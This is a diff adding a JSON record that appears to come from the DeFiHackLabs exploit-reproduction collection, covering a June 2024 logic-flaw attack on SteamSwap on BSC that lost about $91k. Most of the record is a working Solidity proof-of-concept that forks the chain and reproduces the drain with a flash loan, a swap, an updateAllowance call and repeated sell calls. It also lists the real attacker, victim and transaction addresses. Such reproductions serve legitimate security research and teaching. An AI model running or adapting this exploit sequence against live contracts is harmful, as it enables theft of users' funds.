@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240606_steamswap",
+  "slug": "steamswap_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "SteamSwap",
+  "attack_date": "2024-06-06",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SteamSwap - Logic Flaw - Lost: ~$91k - Lost: ~$91k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$91k\n// Attacker : https://bscscan.com/address/0xb2d546547168f61debf0a780210b5591e4dd39a8\n// Attack Contract : https://bscscan.com/address/0xa4fd1beac3b5fb78a8ec074338152100b87437a9\n// Vulnerable Contract : https://bscscan.com/address/0xb7d0a1adafa3e9e8d8e244c20b6277bee17a09b6\n// Attack Tx : https://bscscan.com/tx/0x40f3bdd0a3a8d0476ae6aa2875dc2ec60b80812e2a394b67a88260df57c65522\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xb7d0a1adafa3e9e8d8e244c20b6277bee17a09b6#code\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy :\n// Hacking God :\npragma solidity ^0.8.0;\n\ninterface IMineSTM {\n    function updateAllowance() external;\n    function sell(\n        uint256 amount\n    ) external;\n}\n\ninterface ICake_LP {\n    function sync() external;\n}\n\ncontract SteamSwap is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 39_381_373;\n\n    address internal constant Cake_LP = 0x2E45AEf311706e12D48552d0DaA8D9b8fb764B1C;\n    address internal constant PancakeV3Pool = 0x92b7807bF19b7DDdf89b706143896d05228f3121;\n    address internal constant PancakeRouter = 0x0ff0eBC65deEe10ba34fd81AfB6b95527be46702;\n    address internal constant BUSD = 0x55d398326f99059fF775485246999027B3197955;\n    address internal constant STM = 0xBd0DF7D2383B1aC64afeAfdd298E640EfD9864e0;\n    address internal constant MineSTM = 0xb7D0A1aDaFA3e9e8D8e244C20B6277Bee17a09b6;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(BUSD);\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        ICake_LP(Cake_LP).sync();\n        uint256 amount0 = 500_000_000_000_000_000_000_000;\n        IPancakeV3PoolActions(PancakeV3Pool).flash(address(this), amount0, 0, \"\");\n    }\n\n    function pancakeV3FlashCallback(uint256, uint256, bytes memory) external {\n        IERC20(BUSD).approve(PancakeRouter, type(uint256).max);\n\n        uint256 balance = IERC20(BUSD).balanceOf(address(this));\n        address[] memory path = new address[](2);\n        path[0] = BUSD;\n        path[1] = STM;\n        IPancakeRouter(payable(PancakeRouter)).swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            balance, 0, path, address(this), 1_717_695_757\n        );\n        IMineSTM(MineSTM).updateAllowance();\n        IERC20(STM).approve(MineSTM, type(uint256).max);\n\n        IMineSTM(MineSTM).sell(788_457_284_784_675_531_947_146);\n        IMineSTM(MineSTM).sell(58_404_243_317_383_372_736_827);\n        IMineSTM(MineSTM).sell(4_326_240_245_732_101_684_211);\n        IMineSTM(MineSTM).sell(32_046_224_042_460_012_475);\n\n        IERC20(BUSD).transfer(PancakeV3Pool, 500_050_000_000_000_000_000_000);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-06/SteamSwap_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$91k"
+  }
+}
